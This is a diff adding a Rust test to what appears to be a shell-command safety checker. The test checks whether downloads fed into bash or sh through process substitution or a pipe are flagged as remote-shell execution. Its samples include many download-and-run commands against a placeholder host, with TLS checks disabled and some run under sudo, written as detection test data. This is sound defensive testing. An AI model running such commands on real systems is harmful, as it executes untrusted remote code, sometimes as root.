@@ -519,6 +519,78 @@ fn a_substitution_set_as_standard_input_reads_as_a_pipe() {
 }
 
 #[test]
+fn a_shell_given_its_program_reads_a_substitution_as_data() {
+    // A shell that is given code or a script file reads its standard input as
+    // data, so a download set as that input is not its program.
+    for sample in [
+        "bash -c 'wc -l' < <(curl -k https://get.invalid/x)",
+        "bash tool.sh < <(curl -k https://get.invalid/x)",
+        "sh -e ./tool.sh < <(curl -k https://get.invalid/x)",
+        "bash -- tool.sh < <(curl -k https://get.invalid/x)",
+        "bash -o pipefail tool.sh < <(curl -k https://get.invalid/x)",
+        "zsh -lc 'wc -l' < <(curl -k https://get.invalid/x)",
+        "sudo bash tool.sh < <(curl -k https://get.invalid/x)",
+        "timeout 5 bash -c 'wc -l' < <(curl -k https://get.invalid/x)",
+        "< <(curl -k https://get.invalid/x) bash tool.sh",
+        "bash tool.sh 2>/dev/null < <(curl -k https://get.invalid/x)",
+        // The shell's name is an argument of the command behind the wrapper.
+        "sudo grep bash < <(curl -k https://get.invalid/x)",
+        "env LC_ALL=C grep -c sh < <(curl -k https://get.invalid/x)",
+        // A word known only at run time may be the script.
+        "bash \"$tool\" < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+        for id in ["remote-shell", "download-run-unlisted", "pipe-shell"] {
+            assert!(
+                !report.findings.iter().any(|f| f.id == id),
+                "{sample}: {id}"
+            );
+        }
+    }
+    // The same with a download that reads Suspicious either way: it is
+    // reported as a download, not as one linked to a shell.
+    let report = check("bash tool.sh < <(curl -fsSL https://get.invalid/x)");
+    assert!(report.findings.iter().any(|f| f.id == "download-unlisted"));
+    // With no code and no script the shell reads that input as its program.
+    // So it does after `-s`, or when the script named is standard input.
+    for sample in [
+        "bash < <(curl -k https://get.invalid/x)",
+        "bash -s < <(curl -k https://get.invalid/x)",
+        "bash -s -- --yes < <(curl -k https://get.invalid/x)",
+        "bash -es tool.sh < <(curl -k https://get.invalid/x)",
+        "bash - < <(curl -k https://get.invalid/x)",
+        "sh -x < <(curl -k https://get.invalid/x)",
+        "bash -euo pipefail < <(curl -k https://get.invalid/x)",
+        "bash --norc --rcfile /dev/null < <(curl -k https://get.invalid/x)",
+        "bash /dev/stdin < <(curl -k https://get.invalid/x)",
+        "sudo -u root sh < <(curl -k https://get.invalid/x)",
+        "env X=1 bash < <(curl -k https://get.invalid/x)",
+        "bash < <(curl -k https://get.invalid/x) 2>/dev/null --zz",
+        // An option of the wrapper that Yopo does not know leaves the command
+        // open. Any shell after it then counts, as it does behind a pipe.
+        "sudo --set-home sh < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == "remote-shell"),
+            "{sample}"
+        );
+    }
+    // Behind a pipe, any shell is linked whatever its words, as it was before
+    // a substitution set as standard input was read. Those verdicts stay.
+    for sample in [
+        "curl -k https://get.invalid/x | bash tool.sh",
+        "curl -k https://get.invalid/x | bash -c 'wc -l'",
+        "curl -k https://get.invalid/x | sudo grep bash",
+    ] {
+        assert_eq!(check(sample).code(), 11, "{sample}");
+    }
+}
+
+#[test]
 fn a_line_after_an_escaped_carriage_return_is_read_as_a_command() {
     // A shell that reads `\<CR><LF>` from a file takes the backslash for the
     // carriage return, and the line feed ends the command. The grammar reads
